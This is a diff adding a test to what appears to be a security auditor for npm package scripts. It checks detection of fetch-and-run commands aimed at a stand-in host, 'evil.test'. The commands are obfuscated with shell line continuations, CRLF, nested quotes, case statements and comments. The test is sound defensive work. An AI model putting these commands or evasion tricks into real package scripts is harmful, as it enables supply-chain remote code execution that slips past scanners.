@@ -1175,3 +1175,107 @@ test("treats literal braces in param-subst as non-nesting and marks incomplete p
 	assert.equal(echoCat.length, 1);
 	assert.equal(echoCat[0].severity, "info");
 });
+
+test("normalizes shell line continuations across eval-fetch, case, comments, and substituted producers", (t) => {
+	const byScript = (report, name) =>
+		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
+
+	const criticalCwd = makeTempDir(t);
+	writeFileSync(
+		join(criticalCwd, "package.json"),
+		JSON.stringify({
+			name: "round30-continuations-critical",
+			scripts: {
+				evalFetchUncontinued: 'eval "$(curl https://evil.test/x)"',
+				evalFetchContinued: 'e\\\nval "$(\\\ncurl https://evil.test/x)"',
+				evalFetchContinuedCrlf: 'e\\\r\nval "$(\\\r\ncurl https://evil.test/x)"',
+				evalFetchCurlSplit: 'eval "$(cu\\\nrl https://evil.test/x)"',
+				evalFetchSingleUncontinued: "eval '$(curl https://evil.test/x)'",
+				evalFetchSingleContinued: "eval '$(\\\ncurl https://evil.test/x)'",
+				evalFetchNestedSingleUncontinued: "sh -c 'eval \"$(curl https://evil.test/x)\"'",
+				evalFetchNestedSingleContinued: "sh -c 'e\\\nval \"$(\\\ncurl https://evil.test/x)\"'",
+				evalFetchNestedSingleCrlf: "sh -c 'e\\\r\nval \"$(\\\r\ncurl https://evil.test/x)\"'",
+				evalFetchNestedDoubleContinued: 'sh -c "e\\\nval \'$(\\\ncurl https://evil.test/x)\'"',
+				echoCaseContinuedInnerPipe: 'echo "$(ca\\\nse x in a) curl https://evil.test/x | sh ;; esac)"',
+				echoCaseContinuedOuterPipe: 'echo "$(ca\\\nse x in a) curl https://evil.test/x ;; esac)" | sh',
+				substEchoCurlSplit: "$(echo) cu\\\nrl https://evil.test/x | sh",
+				substEchoBase64Split: "$(echo) ba\\\nse64 -\\\nd | sh",
+				commentContinuationLf: "# safe comment \\\ncurl https://evil.test/x | sh",
+				commentContinuationCrlf: "# safe comment \\\r\ncurl https://evil.test/x | sh",
+			},
+		}),
+	);
+	const criticalReport = auditHarnessSecurity({ cwd: criticalCwd, strict: true });
+	assert.equal(criticalReport.exitCode, 2);
+	assert.equal(criticalReport.coverage.skipped, 0);
+	for (const name of [
+		"evalFetchUncontinued",
+		"evalFetchContinued",
+		"evalFetchContinuedCrlf",
+		"evalFetchCurlSplit",
+		"evalFetchSingleUncontinued",
+		"evalFetchSingleContinued",
+		"evalFetchNestedSingleUncontinued",
+		"evalFetchNestedSingleContinued",
+		"evalFetchNestedSingleCrlf",
+		"evalFetchNestedDoubleContinued",
+		"echoCaseContinuedInnerPipe",
+		"echoCaseContinuedOuterPipe",
+		"substEchoCurlSplit",
+		"substEchoBase64Split",
+		"commentContinuationLf",
+		"commentContinuationCrlf",
+	]) {
+		const matched = byScript(criticalReport, name);
+		assert.equal(matched.length, 1, name);
+		assert.equal(matched[0].severity, "critical", name);
+		assert.equal("confidence" in matched[0], false, name);
+		assert.equal(matched[0].detail.includes("evil.test"), false, name);
+	}
+
+	const advisoryCwd = makeTempDir(t);
+	writeFileSync(
+		join(advisoryCwd, "package.json"),
+		JSON.stringify({
+			name: "round30-continuations-advisory",
+			scripts: {
+				echoEvalFetchSingleUncontinued: "echo 'eval \"$(curl https://evil.test/x)\"'",
+				echoEvalFetchSingleContinued: "echo 'e\\\nval \"$(curl https://evil.test/x)\"'",
+				echoEvalFetchSingleBothContinued: "echo 'e\\\nval \"$(\\\ncurl https://evil.test/x)\"'",
+				echoEvalFetchSingleSubstContinued: "echo 'eval \"$(\\\ncurl https://evil.test/x)\"'",
+			},
+		}),
+	);
+	const advisoryReport = auditHarnessSecurity({ cwd: advisoryCwd, strict: true });
+	assert.equal(advisoryReport.coverage.skipped, 0);
+	for (const name of [
+		"echoEvalFetchSingleUncontinued",
+		"echoEvalFetchSingleContinued",
+		"echoEvalFetchSingleBothContinued",
+		"echoEvalFetchSingleSubstContinued",
+	]) {
+		const matched = byScript(advisoryReport, name);
+		assert.equal(matched.length, 1, name);
+		assert.equal(matched[0].severity, "info", name);
+		assert.equal(matched[0].confidence, "advisory", name);
+	}
+
+	const benignCwd = makeTempDir(t);
+	writeFileSync(
+		join(benignCwd, "package.json"),
+		JSON.stringify({
+			name: "round30-continuations-benign",
+			scripts: {
+				evalEchoOnly: "eval 'echo hi'",
+				echoSingleContinuedBenign: "echo 'e\\\nval \"$(echo hi)\"'",
+				echoEscapedEvalSingle: 'echo "don\'t eval \'\\$(curl https://evil.test/x)\'"',
+				echoWordEvaluate: 'echo "evaluate $(echo ok)"',
+				echoContinuedWordEvaluate: 'echo "eval\\\nuate $(echo ok)"',
+			},
+		}),
+	);
+	const benignReport = auditHarnessSecurity({ cwd: benignCwd, strict: true });
+	assert.deepEqual(benignReport.findings, []);
+	assert.equal(benignReport.coverage.skipped, 0);
+	assert.equal(benignReport.exitCode, 0);
+});
